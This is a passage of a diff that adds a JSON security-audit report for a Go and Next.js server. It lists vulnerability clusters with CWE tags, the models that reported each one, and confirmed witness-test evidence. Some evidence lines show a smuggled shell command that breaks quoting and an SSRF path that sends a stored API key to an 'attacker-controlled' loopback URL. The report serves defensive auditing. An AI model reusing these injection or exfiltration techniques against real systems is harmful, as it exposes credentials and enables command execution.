+          "title": "Missing CSRF protection on cookie-authenticated mutating API endpoints",
+          "models": [
+            "gemini-helium",
+            "gemini-4-neon"
+          ],
+          "model_count": 2,
+          "witness": null
+        },
+        {
+          "cluster_id": "V3-08",
+          "severity": "medium",
+          "domain": "V3",
+          "file_path": "server/rbac.go",
+          "start_line": 55,
+          "end_line": 107,
+          "cwe": "CWE-200",
+          "asvs": "V4",
+          "title": "Fail-open default role & overbroad permRead expose traffic, workspace, LLM logs & audits",
+          "models": [
+            "gemini-helium"
+          ],
+          "model_count": 1,
+          "witness": null
+        },
+        {
+          "cluster_id": "V3-09",
+          "severity": "critical",
+          "domain": "V3",
+          "file_path": "server/rbac.go",
+          "start_line": 77,
+          "end_line": 109,
+          "cwe": "CWE-863",
+          "asvs": "V4",
+          "title": "Denylist RBAC grants operator role access to self-update, MCP, custom tools, skills & settings",
+          "models": [
+            "gemini-helium",
+            "gemini-4-neon",
+            "deepseek-flash",
+            "deepseek-v4-pro"
+          ],
+          "model_count": 4,
+          "witness": {
+            "verdict": "CONFIRMED",
+            "witness_sha256": "958192278ec91d6461cb54c9778ce9a2e7552345b6eb87f592f1f9c8fa2c2688",
+            "test_file_path": "server/witness_v3_09_test.go",
+            "key_evidence": [
+              "witness_v3_09_test.go:34: privilege escalation: operator role authorized for administrative route POST /api/update/apply (required permission=2)",
+              "witness_v3_09_test.go:34: privilege escalation: operator role authorized for administrative route POST /api/update/rollback (required permission=2)"
+            ]
+          }
+        },
+        {
+          "cluster_id": "V3-10",
+          "severity": "medium",
+          "domain": "V3",
+          "file_path": "server/rbac.go",
+          "start_line": 86,
+          "end_line": 98,
+          "cwe": "CWE-863",
+          "asvs": "V4",
+          "title": "approver role over-privileged with signing key rotation, release creation & rollback",
+          "models": [
+            "gemini-4-neon"
+          ],
+          "model_count": 1,
+          "witness": null
+        },
+        {
+          "cluster_id": "V3-11",
+          "severity": "high",
+          "domain": "V3",
+          "file_path": "server/rbac.go",
+          "start_line": 189,
+          "end_line": 270,
+          "cwe": "CWE-863",
+          "asvs": "V4",
+          "title": "Delegated admin can reset passwords, demote, disable or delete other admin accounts",
+          "models": [
+            "gemini-helium"
+          ],
+          "model_count": 1,
+          "witness": {
+            "verdict": "CONFIRMED",
+            "witness_sha256": "08c46b66399667f9b8ce2ce1c52a33fd8701ab5f1f873ce5a5bd5585fd225ccc",
+            "test_file_path": "server/witness_v3_11_test.go",
+            "key_evidence": [
+              "witness_v3_11_test.go:51: delegated admin target-role guard missing: secUpdateUser reaches UpdateSecurityUser without verifying the target account's admin/builtin status",
+              "--- FAIL: TestWitness_V3_11 (0.00s)"
+            ]
+          }
+        },
+        {
+          "cluster_id": "V3-12",
+          "severity": "critical",
+          "domain": "V3",
+          "file_path": "server/server.go",
+          "start_line": 1574,
+          "end_line": 2151,
+          "cwe": "CWE-918",
+          "asvs": "V13",
+          "title": "SSRF & stored LLM API key exfiltration via base_url override in testLLM / pgListModels",
+          "models": [
+            "gemini-helium",
+            "gemini-4-neon",
+            "deepseek-flash",
+            "deepseek-v4-pro"
+          ],
+          "model_count": 4,
+          "witness": {
+            "verdict": "CONFIRMED",
+            "witness_sha256": "db8401f2d226e95c9e71fb1639a9c5d74e71e0820875e9448cca4dc9c07a6d50",
+            "test_file_path": "server/witness_v3_12_test.go",
+            "key_evidence": [
+              "witness_v3_12_test.go:49: SSRF / API key exfiltration: stored LLM API key was sent to attacker-controlled base_url \"http://127.0.0.1:41913\" (captured headers=\"Bearer witness-v3-12-secret-llm-key-DO-NOT-LEAK\\n\\n\\n\")",
+              "--- FAIL: TestWitness_V3_12 (0.00s)"
+            ]
+          }
+        },
+        {
+          "cluster_id": "V3-13",
+          "severity": "high",
+          "domain": "V3",
+          "file_path": "server/server.go",
+          "start_line": 3708,
+          "end_line": 3713,
+          "cwe": "CWE-78",
+          "asvs": "V14",
+          "title": "Unvalidated python_interpreter setting allows arbitrary executable path configuration",
+          "models": [
+            "gemini-helium"
+          ],
+          "model_count": 1,
+          "witness": null
+        },
+        {
+          "cluster_id": "V3-14",
+          "severity": "medium",
+          "domain": "V3",
+          "file_path": "server/server_mgmt.go",
+          "start_line": 148,
+          "end_line": 148,
+          "cwe": "CWE-400",
+          "asvs": "V13",
+          "title": "Unbounded JSON & Base64 request body decoding enables memory-exhaustion DoS",
+          "models": [
+            "gemini-helium",
+            "gemini-4-neon"
+          ],
+          "model_count": 2,
+          "witness": null
+        },
+        {
+          "cluster_id": "V4-01",
+          "severity": "medium",
+          "domain": "V4",
+          "file_path": "notify/http.go",
+          "start_line": 107,
+          "end_line": 119,
+          "cwe": "CWE-200",
+          "asvs": "V9",
+          "title": "Notification HTTP client allows same-host HTTPS-to-HTTP downgrade & inherits env proxy",
+          "models": [
+            "gemini-helium"
+          ],
+          "model_count": 1,
+          "witness": null
+        },
+        {
+          "cluster_id": "V4-02",
+          "severity": "medium",
+          "domain": "V4",
+          "file_path": "server/chatupload.go",
+          "start_line": 126,
+          "end_line": 139,
+          "cwe": "CWE-400",
+          "asvs": "V12",
+          "title": "Unbounded infinite loop on duplicate long filenames in chat upload",
+          "models": [
+            "gemini-helium"
+          ],
+          "model_count": 1,
+          "witness": null
+        },
+        {
+          "cluster_id": "V4-03",
+          "severity": "high",
+          "domain": "V4",
+          "file_path": "server/customtool.go",
+          "start_line": 441,
+          "end_line": 498,
+          "cwe": "CWE-918",
+          "asvs": "V13",
+          "title": "Custom HTTP tools bypass egress allowlist & lack internal-address SSRF dialer guard",
+          "models": [
+            "gemini-helium",
+            "gemini-4-neon",
+            "deepseek-flash",
+            "deepseek-v4-pro"
+          ],
+          "model_count": 4,
+          "witness": {
+            "verdict": "CONFIRMED",
+            "witness_sha256": "4d75f5532dd6d0a63a974b550d5371805d3695e7178c08930759d4d70f4e1785",
+            "test_file_path": "server/witness_v4_03_test.go",
+            "key_evidence": [
+              "witness_v4_03_test.go:53: SSRF: custom HTTP tool dialed an internal loopback endpoint (1 request(s) received at http://127.0.0.1:41045); result={\"body\":\"internal-secret\",\"status\":200}",
+              "--- FAIL: TestWitness_V4_03 (0.00s)"
+            ]
+          }
+        },
+        {
+          "cluster_id": "V4-04",
+          "severity": "critical",
+          "domain": "V4",
+          "file_path": "server/customtool.go",
+          "start_line": 518,
+          "end_line": 524,
+          "cwe": "CWE-78",
+          "asvs": "V5",
+          "title": "Second-order sequential placeholder substitution breaks shell quoting in custom command tools",
+          "models": [
+            "gemini-helium",
+            "gemini-4-neon",
+            "deepseek-flash"
+          ],
+          "model_count": 3,
+          "witness": {
+            "verdict": "CONFIRMED",
+            "witness_sha256": "0feeaf8f870048817ed9cb3f4735f1a05c100f92e842e06f672896dd032a46bb",
+            "test_file_path": "server/witness_v4_04_test.go",
+            "key_evidence": [
+              "witness_v4_04_test.go:28: renderTemplate re-substituted a placeholder nested inside a quoted parameter value; rendered command escapes shell quoting: \"echo ''safe'\\\\''; printf ARTEX_V4_04_SHELL_INJECTION_MARKER; echo '\\\\''''\"",
+              "--- FAIL: TestWitness_V4_04 (0.00s)"
+            ]
+          }
+        },
+        {
+          "cluster_id": "V4-05",
+          "severity": "medium",
+          "domain": "V4",
+          "file_path": "server/security_audit.go",
+          "start_line": 134,
+          "end_line": 149,
+          "cwe": "CWE-1236",
+          "asvs": "V5",
+          "title": "Security audit CSV export lacks spreadsheet formula injection neutralization",
+          "models": [
+            "gemini-helium",
+            "deepseek-flash"
+          ],
+          "model_count": 2,
+          "witness": null
+        },
+        {
+          "cluster_id": "V4-06",
+          "severity": "medium",
+          "domain": "V4",
+          "file_path": "server/security_evolution.go",
+          "start_line": 311,
+          "end_line": 324,
+          "cwe": "CWE-347",
+          "asvs": "V14",
+          "title": "Release package verification trusts embedded public key without pinning",
+          "models": [
+            "gemini-helium"
+          ],
+          "model_count": 1,
+          "witness": null
+        },
+        {
+          "cluster_id": "V4-07",
+          "severity": "high",
+          "domain": "V4",
+          "file_path": "server/sync_scopesentry.go",
+          "start_line": 161,
+          "end_line": 182,
+          "cwe": "CWE-200",
+          "asvs": "V13",
+          "title": "ScopeSentry datasource URL update exfiltrates stored X-API-Key to attacker host",
+          "models": [
+            "gemini-helium"
+          ],
+          "model_count": 1,
+          "witness": null
+        },
+        {
+          "cluster_id": "V4-08",
+          "severity": "medium",
+          "domain": "V4",
+          "file_path": "server/task_archive_package.go",
+          "start_line": 690,
+          "end_line": 694,
+          "cwe": "CWE-409",
+          "asvs": "V12",
+          "title": "Integer overflow in task archive extraction size ceiling check",
+          "models": [
+            "gemini-helium"
+          ],
+          "model_count": 1,
+          "witness": null
+        },
+        {
+          "cluster_id": "V4-09",
+          "severity": "high",
+          "domain": "V4",
+          "file_path": "server/workspace.go",
+          "start_line": 44,
+          "end_line": 53,
+          "cwe": "CWE-59",
+          "asvs": "V12",
+          "title": "Workspace path jail confines paths lexically without EvalSymlinks (symlink escape)",
+          "models": [
+            "gemini-helium",
+            "gemini-4-neon",
+            "deepseek-flash",
+            "deepseek-v4-pro"
+          ],
+          "model_count": 4,
+          "witness": {
+            "verdict": "CONFIRMED",
+            "witness_sha256": "467ef3e1acb1664e730a88b62fffeb9525c2b13025765d94d996f0d8904916eb",
+            "test_file_path": "server/witness_v4_09_test.go",
+            "key_evidence": [
+              "witness_v4_09_test.go:98: workspace read followed symlink outside root and leaked sentinel content: status=200 body=\"{\\\"binary\\\":false,\\\"content\\\":\\\"WITNESS_V4_09_SECRET\\\",\\\"path\\\":\\\"link/secret.txt\\\",\\\"size\\\":20}\\n\"",
+              "--- FAIL: TestWitness_V4_09 (0.00s)"
+            ]
+          }
+        },
+        {
+          "cluster_id": "V4-10",
+          "severity": "low",
+          "domain": "V4",
+          "file_path": "server/workspace.go",
+          "start_line": 254,
+          "end_line": 258,
+          "cwe": "CWE-459",
+          "asvs": "V12",
+          "title": "Missing MultipartForm.RemoveAll() leaks temporary files on large uploads",
+          "models": [
+            "gemini-4-neon"
+          ],
+          "model_count": 1,
+          "witness": null
+        },
+        {
+          "cluster_id": "V4-11",
+          "severity": "low",
+          "domain": "V4",
+          "file_path": "traffic/archive.go",
+          "start_line": 81,
+          "end_line": 90,
+          "cwe": "CWE-22",
+          "asvs": "V12",
+          "title": "Missing filepath.IsLocal validation on legacy traffic path reads",
+          "models": [
+            "gemini-helium"
+          ],
+          "model_count": 1,
+          "witness": null
+        },
+        {
+          "cluster_id": "V4-12",
+          "severity": "high",
+          "domain": "V4",
+          "file_path": "traffic/traffic.go",
+          "start_line": 270,
+          "end_line": 273,
+          "cwe": "CWE-284",
+          "asvs": "V13",
+          "title": "Traffic proxy passthrough cache permanently bypasses egress allowlist for HTTPS tunnels",
+          "models": [
+            "gemini-helium",
+            "gemini-4-neon"
+          ],
+          "model_count": 2,
+          "witness": null
+        },
+        {
+          "cluster_id": "V4-13",
+          "severity": "medium",
+          "domain": "V4",
+          "file_path": "traffic/traffic.go",
+          "start_line": 640,
+          "end_line": 651,
+          "cwe": "CWE-200",
+          "asvs": "V8",
+          "title": "Plaintext captured traffic blobs and directories created world-readable",
+          "models": [
+            "gemini-helium"
+          ],
+          "model_count": 1,
+          "witness": null
+        },
+        {
+          "cluster_id": "V5-01",
+          "severity": "low",
+          "domain": "V5",
+          "file_path": "db/analysis.go",
+          "start_line": 318,
+          "end_line": 360,
+          "cwe": "CWE-362",
+          "asvs": "V11",
+          "title": "Race condition in PromoteSASTIssueToFinding can create duplicate finding rows",
+          "models": [
+            "gemini-helium"
+          ],
+          "model_count": 1,
+          "witness": null
+        },
+        {
+          "cluster_id": "V5-02",
+          "severity": "medium",
+          "domain": "V5",
+          "file_path": "db/analysis.go",
+          "start_line": 745,
+          "end_line": 790,
+          "cwe": "CWE-840",
+          "asvs": "V11",
+          "title": "DecidePatchCandidate approves draft/failed patches without state-machine or SoD guards",
+          "models": [
+            "gemini-helium",
+            "gemini-4-neon"
+          ],
+          "model_count": 2,
+          "witness": null
+        },
+        {
+          "cluster_id": "V5-03",
+          "severity": "medium",
+          "domain": "V5",
+          "file_path": "db/analysis.go",
+          "start_line": 1388,
+          "end_line": 1414,
+          "cwe": "CWE-345",
+          "asvs": "V11",
+          "title": "UpsertAuditFileCache trusts caller-supplied CacheKey/Namespace over content hash",
+          "models": [
+            "gemini-helium",
+            "gemini-4-neon"
+          ],
+          "model_count": 2,
+          "witness": null
+        },
+        {
+          "cluster_id": "V5-04",
+          "severity": "medium",
+          "domain": "V5",
+          "file_path": "db/approvals.go",
+          "start_line": 41,
+          "end_line": 55,
+          "cwe": "CWE-178",
+          "asvs": "V4",
+          "title": "Case-sensitive DB uniqueness on sec_approvals.actor conflicts with case-insensitive Go checks",
+          "models": [
+            "gemini-helium"
+          ],
+          "model_count": 1,
+          "witness": null
+        },
+        {
+          "cluster_id": "V5-05",
+          "severity": "high",
+          "domain": "V5",
+          "file_path": "db/config.go",
+          "start_line": 160,
+          "end_line": 184,
+          "cwe": "CWE-312",
+          "asvs": "V6",
+          "title": "LLM provider API keys stored in cleartext despite available secretbox encryption",
+          "models": [
+            "gemini-helium",
+            "gemini-4-neon",
+            "deepseek-flash",
+            "deepseek-v4-pro"
+          ],
+          "model_count": 4,
+          "witness": null
+        },
+        {
+          "cluster_id": "V5-06",
+          "severity": "medium",
+          "domain": "V5",
+          "file_path": "db/db.go",
+          "start_line": 129,
+          "end_line": 157,
+          "cwe": "CWE-89",
+          "asvs": "V5",
+          "title": "Unescaped SQL identifier in ensureDatabase CREATE DATABASE statement",
+          "models": [
+            "gemini-helium"
+          ],
+          "model_count": 1,
+          "witness": null
+        },
+        {
+          "cluster_id": "V5-07",
+          "severity": "high",
+          "domain": "V5",
+          "file_path": "db/schema.sql",
+          "start_line": 1341,
+          "end_line": 1349,
+          "cwe": "CWE-312",
+          "asvs": "V6",
+          "title": "Plaintext storage of notification channel credentials in database schema",
+          "models": [
+            "deepseek-v4-pro"
+          ],
+          "model_count": 1,
+          "witness": null
+        },
+        {
+          "cluster_id": "V5-08",
+          "severity": "medium",
+          "domain": "V5",
+          "file_path": "db/security_audit.go",
+          "start_line": 205,
+          "end_line": 247,
+          "cwe": "CWE-345",
+          "asvs": "V7",
+          "title": "VerifySecurityChain falsely reports breaks on bounded checks or >100k events",
+          "models": [
+            "gemini-helium",
+            "gemini-4-neon"
+          ],
+          "model_count": 2,
+          "witness": null
+        },
+        {
+          "cluster_id": "V5-09",
+          "severity": "high",
+          "domain": "V5",
+          "file_path": "db/security_evolution.go",
+          "start_line": 269,
+          "end_line": 330,
+          "cwe": "CWE-362",
+          "asvs": "V11",
+          "title": "Non-transactional dual-approval race allows overriding rejected upgrade proposals",
+          "models": [
+            "gemini-helium",
+            "gemini-4-neon"
+          ],
+          "model_count": 2,
+          "witness": null
+        },
+        {
+          "cluster_id": "V5-10",
+          "severity": "medium",
+          "domain": "V5",
+          "file_path": "db/security_evolution.go",
+          "start_line": 574,
+          "end_line": 655,
+          "cwe": "CWE-362",
+          "asvs": "V11",
+          "title": "Non-transactional release signing & rollback allow double-release / stale snapshots",
+          "models": [
+            "gemini-helium"
+          ],
+          "model_count": 1,
+          "witness": null
+        },
+        {
+          "cluster_id": "V5-11",
+          "severity": "high",
+          "domain": "V5",
+          "file_path": "db/security_evolution.go",
+          "start_line": 660,
+          "end_line": 702,
+          "cwe": "CWE-672",
+          "asvs": "V4",
+          "title": "Expired temporary exception rules frozen permanently into signed release packages",
+          "models": [
+            "gemini-helium"
+          ],
+          "model_count": 1,
+          "witness": null
+        },
+        {
+          "cluster_id": "V5-12",
+          "severity": "medium",
+          "domain": "V5",
+          "file_path": "db/security_intel.go",
+          "start_line": 996,
+          "end_line": 1038,
+          "cwe": "CWE-840",
+          "asvs": "V11",
+          "title": "PromoteRuleImport overwrites approved rule metadata without resetting approval/revoked check",
+          "models": [
+            "gemini-helium"
+          ],
+          "model_count": 1,
+          "witness": null
+        },
+        {
+          "cluster_id": "V5-13",
+          "severity": "high",
+          "domain": "V5",
+          "file_path": "db/security_intel.go",
+          "start_line": 1148,
+          "end_line": 1185,
+          "cwe": "CWE-362",
+          "asvs": "V11",
+          "title": "TOCTOU race in TransitionDetectionRule allows activating unapproved or revoked rules",
+          "models": [
+            "gemini-helium",
+            "gemini-4-neon"
+          ],
+          "model_count": 2,
+          "witness": null
+        },
+        {
+          "cluster_id": "V5-14",
+          "severity": "high",
+          "domain": "V5",
+          "file_path": "db/security_intel.go",
+          "start_line": 1245,
+          "end_line": 1280,
+          "cwe": "CWE-840",
+          "asvs": "V11",
+          "title": "RollbackDetectionRule bypasses re-approval, ignores revoked status, and races on versions",
+          "models": [
+            "gemini-helium",
+            "deepseek-flash"
+          ],
+          "model_count": 2,
+          "witness": null
+        },
+        {
+          "cluster_id": "V5-15",
+          "severity": "high",
+          "domain": "V5",
+          "file_path": "db/security_policy.go",
+          "start_line": 46,
+          "end_line": 118,
+          "cwe": "CWE-636",
+          "asvs": "V1",
+          "title": "Runtime security policy controls (EmergencyStop, ReadOnlyMode, EgressMode) fail open on DB errors",
+          "models": [
+            "gemini-helium",
+            "gemini-4-neon"
+          ],
+          "model_count": 2,
+          "witness": {
+            "verdict": "CONFIRMED",
+            "witness_sha256": "e5813494ea8f169a6aeeca759fdb4797dc738204cf5fa4d9059925100dc9ff37",
+            "test_file_path": "db/witness_v5_15_test.go",
+            "key_evidence": [
+              "witness_v5_15_test.go:36: GetRuntimePolicy failed open on DB error: emergency_stop=false read_only_mode=false egress_mode=\"off\"",
+              "--- FAIL: TestWitness_V5_15 (0.00s)"
+            ]
+          }
+        },
+        {
+          "cluster_id": "V5-16",
+          "severity": "high",
+          "domain": "V5",
+          "file_path": "db/security_policy.go",
+          "start_line": 107,
+          "end_line": 118,
+          "cwe": "CWE-362",
+          "asvs": "V3",
+          "title": "Non-atomic BumpSessionEpoch race can roll back global session revocation epoch",
+          "models": [
+            "gemini-4-neon",
+            "deepseek-v4-pro"
+          ],
+          "model_count": 2,
+          "witness": null
+        },
+        {
+          "cluster_id": "V5-17",
+          "severity": "medium",
+          "domain": "V5",
+          "file_path": "db/security_validation.go",
+          "start_line": 170,
+          "end_line": 253,
+          "cwe": "CWE-863",
+          "asvs": "V11",
+          "title": "StartValidationRun does not enforce approved window_start time & allows mutating approved plans",
+          "models": [
+            "gemini-helium",
+            "gemini-4-neon",
+            "deepseek-v4-pro"
+          ],
+          "model_count": 3,
+          "witness": null
+        },
+        {
+          "cluster_id": "V5-18",
+          "severity": "high",
+          "domain": "V5",
+          "file_path": "db/task_archives_restore.go",
+          "start_line": 245,
+          "end_line": 667,
+          "cwe": "CWE-639",
+          "asvs": "V4",
+          "title": "Task archive restore trusts archived task_id/exploration_id without ownership validation",
+          "models": [
+            "gemini-helium",
+            "deepseek-flash"
+          ],
+          "model_count": 2,
+          "witness": null
+        },
+        {
+          "cluster_id": "V5-19",
+          "severity": "medium",
+          "domain": "V5",
+          "file_path": "db/users.go",
+          "start_line": 99,
+          "end_line": 113,
+          "cwe": "CWE-613",
+          "asvs": "V3",
+          "title": "UpdateSecurityUser does not bump token_version on role change or account disablement",
+          "models": [
+            "gemini-helium",
+            "gemini-4-neon"
+          ],
+          "model_count": 2,
+          "witness": null
+        },
+        {
+          "cluster_id": "V6-01",
+          "severity": "medium",
+          "domain": "V6",
+          "file_path": "web/src/app/(main)/system/intercept/page.tsx",
+          "start_line": 170,
+          "end_line": 208,
+          "cwe": "CWE-636",
+          "asvs": "V1",
+          "title": "UI fallback judge defaults to fail-open ('allow') & allows overwriting policy after failed load",
+          "models": [
+            "gemini-helium"
+          ],
+          "model_count": 1,
+          "witness": null
+        },
+        {
+          "cluster_id": "V6-02",
+          "severity": "low",
+          "domain": "V6",
+          "file_path": "web/src/app/(main)/system/llm/page.tsx",
+          "start_line": 649,
+          "end_line": 657,
+          "cwe": "CWE-312",
+          "asvs": "V8",
+          "title": "Proxy URLs with embedded credentials displayed in plaintext in LLM settings UI",
+          "models": [
+            "gemini-helium"
+          ],
+          "model_count": 1,
+          "witness": null
+        },
+        {
+          "cluster_id": "V6-03",
+          "severity": "medium",
+          "domain": "V6",
+          "file_path": "web/src/app/(main)/system/mcp/page.tsx",
+          "start_line": 104,
+          "end_line": 108,
+          "cwe": "CWE-200",
+          "asvs": "V8",
+          "title": "MCP admin UI renders server env secrets in plaintext",
+          "models": [
+            "deepseek-flash"
+          ],
+          "model_count": 1,
+          "witness": null
+        },
+        {
+          "cluster_id": "V6-04",
+          "severity": "low",
+          "domain": "V6",
+          "file_path": "web/src/app/(main)/system/settings/_components/update-card.tsx",
+          "start_line": 223,
+          "end_line": 232,
+          "cwe": "CWE-79",
+          "asvs": "V5",
+          "title": "Unvalidated external changelog URL scheme rendered in anchor href",
+          "models": [
+            "gemini-helium",
+            "gemini-4-neon"
+          ],
+          "model_count": 2,
+          "witness": null
+        },
+        {
+          "cluster_id": "V6-05",
+          "severity": "high",
+          "domain": "V6",
+          "file_path": "web/src/lib/api.ts",
+          "start_line": 253,
+          "end_line": 262,
+          "cwe": "CWE-598",
+          "asvs": "V3",
+          "title": "Bearer JWT leaked in URL query string for Server-Sent Events (SSE)",
+          "models": [
+            "gemini-helium",
+            "gemini-4-neon",
+            "deepseek-flash",
+            "deepseek-v4-pro"
+          ],
+          "model_count": 4,
+          "witness": null
+        },
+        {
+          "cluster_id": "V6-06",
+          "severity": "medium",
+          "domain": "V6",
+          "file_path": "web/src/lib/api.ts",
+          "start_line": 1247,
+          "end_line": 1272,
+          "cwe": "CWE-20",
+          "asvs": "V5",
+          "title": "Inconsistent URL encoding in API client allows path/query parameter injection",
+          "models": [
+            "gemini-helium"
+          ],
+          "model_count": 1,
+          "witness": null
+        },
+        {
+          "cluster_id": "V6-07",
+          "severity": "low",
+          "domain": "V6",
+          "file_path": "web/src/lib/api.ts",
+          "start_line": 1326,
+          "end_line": 1347,
+          "cwe": "CWE-209",
+          "asvs": "V7",
+          "title": "Direct fetch() helpers bypass centralized 401 cleanup and expose raw error bodies",
+          "models": [
+            "gemini-helium"
+          ],
+          "model_count": 1,
+          "witness": null
+        },
+        {
+          "cluster_id": "V6-08",
+          "severity": "high",
+          "domain": "V6",
+          "file_path": "web/src/lib/auth.ts",
+          "start_line": 20,
+          "end_line": 29,
+          "cwe": "CWE-922",
+          "asvs": "V3",
+          "title": "Long-lived session JWT stored in localStorage and non-HttpOnly, non-Secure cookie",
+          "models": [
+            "gemini-helium",
+            "gemini-4-neon",
+            "deepseek-flash",
+            "deepseek-v4-pro"
+          ],
+          "model_count": 4,
+          "witness": null
+        },
+        {
+          "cluster_id": "V6-09",
+          "severity": "medium",
+          "domain": "V6",
+          "file_path": "web/src/lib/auth.ts",
+          "start_line": 31,
+          "end_line": 42,
+          "cwe": "CWE-863",
+          "asvs": "V4",
+          "title": "Client-side RBAC helper trusts unverified base64 JWT payload",
+          "models": [
+            "deepseek-flash"
+          ],
+          "model_count": 1,
+          "witness": null
+        },
+        {
+          "cluster_id": "V6-10",
+          "severity": "medium",
+          "domain": "V6",
+          "file_path": "web/src/lib/cookie.client.ts",
+          "start_line": 10,
+          "end_line": 20,
+          "cwe": "CWE-614",
+          "asvs": "V3",
+          "title": "Client cookie utility omits value encoding, SameSite, and Secure attributes",
+          "models": [
+            "gemini-helium",
+            "gemini-4-neon"
+          ],
+          "model_count": 2,
+          "witness": null
+        },
+        {
+          "cluster_id": "V6-11",
+          "severity": "medium",
+          "domain": "V6",
+          "file_path": "web/src/proxy.ts",
+          "start_line": 6,
+          "end_line": 25,
+          "cwe": "CWE-287",
+          "asvs": "V3",
+          "title": "Next.js proxy middleware trusts unverified artex_token cookie presence only",
+          "models": [
+            "gemini-helium",
+            "gemini-4-neon",
+            "deepseek-flash"
+          ],
+          "model_count": 3,
+          "witness": null
+        }
+      ]
+    }
+  }
+}
